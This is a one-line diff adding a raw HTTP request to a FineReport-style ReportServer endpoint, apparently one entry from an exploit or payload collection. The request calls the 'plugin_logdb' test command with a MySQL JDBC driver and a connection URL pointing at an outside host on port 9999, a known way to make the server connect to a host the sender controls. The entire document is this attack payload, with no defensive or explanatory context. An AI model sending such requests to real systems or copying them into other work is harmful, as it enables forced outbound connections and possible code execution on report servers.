@@ -1,0 +1,1 @@
+GET /WebReport/ReportServer?op=plugin_logdb&cmd=test&driver=com.mysql.jdbc.Driver&url=jdbc:mysql://114.114.114.114:9999/finelog_bbpt?useUnicode=true&characterEncoding=UTF-8&username=public&password=123 HTTP/1.1
